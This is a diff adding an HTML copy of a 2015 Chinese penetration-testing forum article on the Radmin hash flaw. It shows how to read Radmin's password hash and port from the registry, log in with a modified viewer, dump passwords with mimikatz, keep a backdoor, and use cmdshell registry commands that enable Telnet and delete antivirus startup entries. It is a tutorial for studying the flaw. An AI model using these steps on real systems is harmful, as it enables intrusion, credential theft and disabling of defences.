@@ -1,0 +1,199 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>radmin hash提权漏洞</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>radmin hash提权漏洞</h1>
+
+<div class="meta">
+
+作者：godblack
+
+<br>
+
+发布时间：2015-09-22 16:34:20
+
+<br>
+
+浏览：5863
+
+&nbsp;&nbsp;
+
+评论：0
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">radmin hash提权漏洞</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2015-09-22 16:34:20</span>
+<span class="meta_comments"><a href="articles-31457.html#comments">0</a></span>
+                        <span class="meta_author"><a href="members-profile-4976.html" title="godblack" rel="author" class="article-meta-data"><i class="fa fa-user"></i>godblack</a></span>
+                        <span class="meta_eyes">5863</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+radmin是平时在windows下用的比较多的一个远程管理工具。其具有支持多个连接和IP 过滤(即允许特定的IP控制远程机器)、个性化的档互传、远程关机、支持高分辨率模式、基于Windows NT的安全支持及密码保护以及提供日志文件支持等特性。不过老版本的radmin server2.X、radmin server3.0都存在一个“致命”漏洞 —— radmin hash提权漏洞。<br>
+<br>
+对于该“致命”漏洞我之所以加了引号。是因为该漏洞的利用是需要有一定的前提条件的。即：要获取读取系统注册表的权限（并不需要有写权限）。当然，获得此权限的方法很多。基本上取得webshell、cmdshell后都能获取该权限。<br>
+<br>
+<strong>一、利用方法</strong><br>
+<br>
+如果不怕麻烦的，可以看下红黑联盟上提供的一个利用OllyDBG进行hash欺骗的详细步骤 —— <a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.2cto.com%2FArticle%2F200801%2F22880.html" target="_blank">反汇编破解Radmin密码实例</a>。当然想省事也有省事的方法，网上早有人制作出了radmin_hash版的viewer程序。<br>
+<br>
+从注册表的下列路径取得所要的hash值和端口值：<div id="code0"><pre><code>HKEY_LOCAL_MACHINESYSTEMRAdminv2.0ServerParametersParameter//默认密码注册表位置<br>
+HKEY_LOCAL_MACHINESYSTEMRAdminv2.0ServerParametersPort //默认端口注册表位置</code></pre></div>parameters下的配置大致如下所示：<div id="code1"><pre><code>[HKEY_LOCAL_MACHINESYSTEMRAdminv2.0ServerParameters]<br>
+"NTAuthEnabled"=hex:00,00,00,00<br>
+"Parameter"=hex:b5,bb,fc,50,93,ba,35,b0,7d,a6,57,f7,d6,f1,9a,a0<br>
+"Port"=hex:11,27,00,00<br>
+"Timeout"=hex:0a,00,00,00<br>
+"EnableLogFile"=hex:01,00,00,00<br>
+"LogFilePath"="c:logfile.txt"<br>
+"FilterIp"=hex:00,00,00,00<br>
+"DisableTrayIcon"=hex:00,00,00,00<br>
+"AutoAllow"=hex:00,00,00,00<br>
+"AskUser"=hex:00,00,00,00<br>
+"EnableEventLog"=hex:00,00,00,00</code></pre></div>有人会问，我如何知道。他用的端口是多少。很简单，自己电脑上装上一个同版本的radmin，注册表中找到相关的位置。将其中的端口的hex值改成和查到的一样，再查看自己的设置里的端口变成了多少。上例中所取的值11 27 00 00 即是10001端口。而通radmin_hash修改版输入32位hash值所就会连接上主机。大致如下图：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1509/1509221638342aeb512b872ba8.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1509/1509221638342aeb512b872ba8.png" class="size-full visible animated" width="458px"></a></div><br>
+<br>
+当然，你如果对网上取到的版本不放心，可以像我一样在沙箱中运行。注意下载该软件时，要关闭杀毒软件，会报是木马的。我这里也分享该软件的下载地址。<br>
+<br>
+<br>
+<br>
+连接完了以后，你就可以为所欲为了。可以利用mimikatz解析用户密码，也可以通过getpw获取用户的sam值，再通过LC5解密。获得密码后，可能通过远程桌面进行连结。（呵呵，多留一个后门总归是好的……）<br>
+<br>
+<strong>二、利用各种shell获取注册表的方法</strong><br>
+<br>
+下面以一个cmdshell为例，解读操作注册表键值的方法。<br>
+<br>
+1、读取注册表（利用regedit导出，利用type查询）<div id="code2"><pre><code>C:&gt;regedit /e 1.reg "HKEY_LOCAL_MACHINESYSTEMCurrentControlSetControlTerminal ServerWinStationsRDP-Tcp"<br>
+C:&gt;type 1.reg | find "PortNumber"<br>
+"PortNumber"=dword:00000d3d<br>
+C:&gt;del 1.reg </code></pre></div>2、修改/删除注册表项<div id="code3"><pre><code>echo Windows Registry Editor Version 5.00 &gt;1.reg<br>
+echo. &gt;&gt;1.reg<br>
+echo [HKEY_LOCAL_MACHINESOFTWAREMicrosoftTelnetServer1.0] &gt;&gt;1.reg<br>
+echo "TelnetPort"=dword:00000913 &gt;&gt;1.reg<br>
+echo "NTLM"=dword:00000001 &gt;&gt;1.reg<br>
+echo. &gt;&gt;1.reg<br>
+regedit /s 1.reg&nbsp; &nbsp;&nbsp; &nbsp;</code></pre></div>上面是利用echo写入一个reg文件，并通过regedit命令导入。而删除操作与上面类似：<div id="code4"><pre><code>要删除一个项，在名字前面加减号，比如：<br>
+[-HKEY_LOCAL_MACHINESYSTEMCurrentControlSetServicesServ-U]<br>
+要删除一个值，在等号后面用减号，比如：<br>
+[HKEY_LOCAL_MACHINESOFTWAREMicrosoftWindowsCurrentVersionRun]<br>
+"KAVRun"=- </code></pre></div>3、inf文件操作<br>
+<br>
+如果regedit命令不允许我们直接操作，我们还可以绕道通过inf文件导入注册表。先建立一个reg.inf文件，内容如下：<div id="code5"><pre><code>[Version]<br>
+Signature="$WINDOWS NT$"<br>
+[DefaultInstall]<br>
+AddReg=My_AddReg_Name<br>
+DelReg=My_DelReg_Name<br>
+[My_AddReg_Name]<br>
+HKLM,SOFTWAREMicrosoftTelnetServer1.0,TelnetPort,0x00010001,2323<br>
+HKLM,SOFTWAREMicrosoftTelnetServer1.0,NTLM,0x00010001,1<br>
+[My_DelReg_Name]<br>
+HKLM,SYSTEMCurrentControlSetServicesServ-U<br>
+HKLM,SOFTWAREMicrosoftWindowsCurrentVersionRun,KAVRun </code></pre></div>然后运行如下命令（假设刚才的inf文件的路径是c:pathreg.inf），即可完成和上面reg文件一样的功能：<div id="code6"><pre><code>rundll32.exe setupapi,InstallHinfSection DefaultInstall 128 c:pathreg.inf </code></pre></div>至于inf文件的内容每项的意思，可以参看DDK帮助手册。<br>
+<br>
+总结：<br>
+<br>
+这也是一个比较老的漏洞了（最早好像是在07年有人发现的）。但很多公司在用的版本中，估计没有升级到radmin3.4的还大有人在，包括我目前的公司在内。呵呵！不要打我公司的注意啊，因为在你看到这篇日志的时候，版本已经升上去了。</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/49/76_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-4976.html"><span class="gif_csc" style="color: #9400D3; text-shadow: 2px 2px 5px #9400D3; font-weight: 800;">godblack</span></a><span class="posts">494篇文章</span><span class="posts">1209篇回复</span><span class="verify"><img src="/images/certification.png" alt="T00ls认证专家。" title="T00ls认证专家。"></span>
+        <p><span class="vcard author"><span class="fn">一个高尚的人，一个纯粹的人，一个有道德的人，一个脱离了低级趣味的人，一个有益于人民的人。</span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
